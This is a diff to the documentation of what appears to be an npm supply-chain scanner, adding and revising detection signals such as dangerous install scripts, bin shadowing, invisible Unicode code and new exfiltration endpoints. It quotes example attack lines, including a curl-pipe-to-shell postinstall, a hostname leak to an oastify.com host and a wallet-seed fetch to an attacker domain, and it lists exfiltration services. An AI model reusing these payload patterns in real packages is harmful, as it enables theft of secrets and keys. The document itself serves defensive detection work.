@@ -145,21 +145,29 @@ Weak on their own; they add up with other signals.
 - **What to do:** read the script and the changelog. If the change is not announced, treat it as a stolen account.
 
 ### `install-script-dangerous`
-**20 points.** The install script downloads or runs commands or packages: `curl`, `wget`, `| sh`, `powershell`, `npx`, `npm install`, `crontab`, `npm publish`, `trufflehog`…
+**20 points.** The install script downloads or runs commands or packages: `curl`, `wget`, `| sh`, `powershell`, `npx`, `npm install`, `crontab`, `npm publish`, `trufflehog`, `git clone`, `pip install`, `certutil`, `deno run https://…`, or code written on the line (`python -c`, `perl -e`, a `node -e` that runs or downloads something). The package's other scripts it calls (`npm run setup`) count too.
 
 - **Example:** `"postinstall": "curl https://example.invalid/p | sh"`.
 - **Legitimate when:** rarely. Some tools download binaries this way.
 - **What to do:** do not install without understanding what is downloaded. `baseline` never accepts this signal.
 
+### `bin-shadow`
+**30 points.** The package installs an executable (`bin`) named after a system command: `node`, `npm`, `git`, `curl`, `python`… npm puts dependencies' `bin` files first in the project's scripts, so an `npm run build` that calls `node` would run the package's one.
+
+- **Example:** `"bin": { "node": "./x.js" }` in a formatting library. It needs no install script to run.
+- **Legitimate when:** only in the programs themselves (`npm`, `yarn`, `pnpm`, `node`), which do not alert. Among the 5,000 most downloaded packages, no other does this.
+- **What to do:** do not install without understanding why. `baseline` never accepts this signal.
+
 ### `install-file-dangerous`
 **30 points.** The file the install script runs downloads, decodes or runs commands.
 
-- **Example:** `"postinstall": "sh install.sh"`, and `install.sh` runs `curl … | sh`. This covers shell scripts; a `setup.js` is analyzed as JavaScript and shows up in the other signals (`network`, `child_process`…).
+- **Example:** `"postinstall": "sh install.sh"`, and `install.sh` runs `curl … | sh`. In a `setup.js`, what counts is a `curl … | sh` written in a string of the file or of what it imports; the rest shows up in the other signals (`network`, `child_process`…).
+- **In an update:** it counts again if the file's content changed.
 - **Legitimate when:** rarely. Some tools download a binary through a shell script.
 - **What to do:** open the file and see what it downloads and from where. `baseline` never accepts this signal.
 
 ### `opaque-install-file`
-**25 points.** The install script runs a file that cannot be read: binary, encrypted, too large or nested too deeply.
+**25 points.** The install script runs a file that cannot be read: binary, encrypted, too large or nested too deeply. In an update, it counts again if the file's content changed.
 
 - **Example:** `"postinstall": "node bundle.js"` with a 6 MB `bundle.js`, as in Shai-Hulud.
 - **What to do:** be suspicious. Legitimate install code is usually short and readable. `baseline` never accepts this signal.
@@ -216,7 +224,7 @@ Weak on their own; they add up with other signals.
 - **What to do:** see which variables are read and where they go. Sending the whole environment out is never legitimate.
 
 ### `exfil-endpoint`
-**40 points.** The code, or the install script, references a service that only exists to receive data: Burp Collaborator and `oastify.com`, interactsh and `oast.*`, `webhook.site`, `requestbin`, `pipedream.net`, `canarytokens`, `dnslog.cn`, `ceye.io` or a Discord webhook with an id.
+**40 points.** The code, or the install script, references a service that only exists to receive data: Burp Collaborator and `oastify.com`, interactsh and `oast.*`, `webhook.site`, `requestbin`, `pipedream.net`, `canarytokens`, `dnslog.cn`, `ceye.io` a Discord webhook with an id or a Telegram bot with its token written in the code.
 
 - **Example:** `https.get("https://" + os.hostname() + ".x1y2.oastify.com")`, the pattern of hundreds of *dependency confusion* packages.
 - **Legitimate when:** almost never: none of the 3,000 legitimate packages tested references these services. Security testing tools may.
@@ -321,6 +329,13 @@ The **Shai-Hulud** pattern (2025): with the npm token of whoever installed it, t
 - **Legitimate when:** it was not seen in any of the 3,000 legitimate packages tested.
 - **What to do:** open the file and scroll the line to the end.
 
+### `invisible-code`
+**40 points.** The file has a run of 16 or more characters no editor shows: Unicode variation selectors and "tags", zero-width characters, Hangul fillers. A string that looks empty (`""`) holds the whole code there, to be decoded and run.
+
+- **Example:** GlassWorm and `os-info-checker-es6` (2025). An emoji has at most seven of these characters in a row.
+- **Legitimate when:** practically never in a library.
+- **What to do:** open the file in an editor that shows invisible characters (VS Code warns) and see what reads that string. `baseline` never accepts this signal.
+
 ### `too-deep`
 **10 points.** The file is nested too deeply for AST analysis and was read as text only. What the text shows scores separately.
 
@@ -347,7 +362,7 @@ The **Shai-Hulud** pattern (2025): with the npm token of whoever installed it, t
 The diff is per package, not per file: a behavior the package already had in some file does not score again when it shows up in another. Running commands through a library (`execa`, `cross-spawn`, `shelljs`, `tinyexec`, `nano-spawn`, `zx`…) counts as already having `child_process`: `default-browser` 5.2 swapped `execa` for `node:child_process` and does not score `new-child_process` for it.
 
 ### `new-endpoint`
-**40 points.** The new version started sending requests to a domain the previous one did not call. It counts an address written in the code itself and passed straight to a network call (`fetch`, `axios.post`, `https.request`, `got`, `new WebSocket`, `xhr.open`, `sendBeacon`), or in a constant at the top of the file. A new subdomain of a domain that was already called does not count (`api.x.com` and `cdn.x.com` are the same `x.com`), nor do `localhost`, the local network and `example.com`.
+**40 points.** The new version started sending requests to a domain the previous one did not call. It counts an address written in the code itself and passed straight to a network call (`fetch`, `axios.post`, `https.request`, `got`, `new WebSocket`, `xhr.open`, `sendBeacon`), in a constant, or in the `src` of an image or script (`img.src = "https://…"`). A new subdomain of a domain that was already called does not count (`api.x.com` and `cdn.x.com` are the same `x.com`), nor do `localhost`, the local network and `example.com`.
 
 - **Example:** `xrpl` 4.2.1 (2025) and `@solana/web3.js` 1.95.7 (2024), two wallet libraries that already used the network, gained a `fetch("https://0x9c.xyz/xc", { headers: { "ad-referral": seed } })` that sent the private key to a domain registered days before. It was the only change: without this signal both were LOW. With it, MEDIUM; counting the version's age (`recent-release`), HIGH.
 - **Legitimate when:** the library started talking to a new service of its own project (`prisma` 7 calls `prisma-generate-server.prisma.workers.dev`) or moved to another domain. In the legitimate packages measured, it happened in 1 of 451 major updates and in none of 2,122 updates within the major.
